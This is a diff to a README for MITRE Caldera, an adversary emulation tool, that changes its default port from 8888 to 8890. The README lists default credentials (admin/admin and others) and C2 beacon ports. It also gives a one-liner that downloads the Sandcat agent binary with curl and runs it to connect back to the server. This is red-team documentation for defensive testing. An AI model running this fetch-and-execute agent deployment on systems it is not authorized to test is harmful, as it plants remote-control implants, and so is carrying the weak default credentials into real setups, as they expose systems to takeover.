@@ -4,13 +4,13 @@
 
 Automated adversary emulation platform built directly on the **MITRE ATT&CK® framework**. Caldera enables security teams, red teams, and purple teams to systematically test enterprise defenses, validate SIEM/EDR detection rules, and emulate realistic advanced persistent threat (APT) campaigns using intelligent software agents.
 
-- **Default Port / Access**: `http://localhost:8888`
+- **Default Port / Access**: `http://localhost:8890`
 - **Default Credentials**:
   - Red Operator: `red` / `admin`
   - Blue Defender: `blue` / `admin`
   - Administrator: `admin` / `admin`
 - **Agent C2 Contacts**:
-  - HTTP Beacon: `http://localhost:8888`
+  - HTTP Beacon: `http://localhost:8890`
   - TCP Contact: Port `7010`
   - UDP Contact: Port `7011`
   - WebSocket Contact: Port `7012`
@@ -23,7 +23,7 @@ Automated adversary emulation platform built directly on the **MITRE ATT&CK® fr
 ```
        +--------------------------------------------------------+
        |                  MITRE CALDERA CORE                    |
-       |  Web UI (8888) | REST API | Planners | Stockpile Repo  |
+       |  Web UI (8890) | REST API | Planners | Stockpile Repo  |
        +---------------------------+----------------------------+
                                    | C2 Beaconing (HTTP/TCP/WS)
              +---------------------+---------------------+
@@ -51,7 +51,7 @@ Automated adversary emulation platform built directly on the **MITRE ATT&CK® fr
 docker compose up -d
 ```
 
-Navigate to `http://localhost:8888` in your browser and log in with username `red` and password `admin`.
+Navigate to `http://localhost:8890` in your browser and log in with username `red` and password `admin`.
 
 ### 2. Deploy a Sandcat Agent (`54ndc47`)
 
@@ -60,10 +60,10 @@ In the Caldera navigation bar:
 1. Navigate to **Agents** -> **Deploy an Agent**.
 2. Select `sandcat (54ndc47)`.
 3. Choose the target operating system (e.g., `Linux`).
-4. Set the **App app.contact.http** field to `http://127.0.0.1:8888` (or your host IP).
+4. Set the **App app.contact.http** field to `http://127.0.0.1:8890` (or your host IP).
 5. Copy the generated deployment one-liner and execute it in a terminal on the target system:
    ```bash
-   server="http://127.0.0.1:8888"; \
+   server="http://127.0.0.1:8890"; \
    curl -s -X POST -H "file:sandcat.go" "$server/file/download" > /tmp/sandcat; \
    chmod +x /tmp/sandcat; \
    /tmp/sandcat -server "$server" -group red
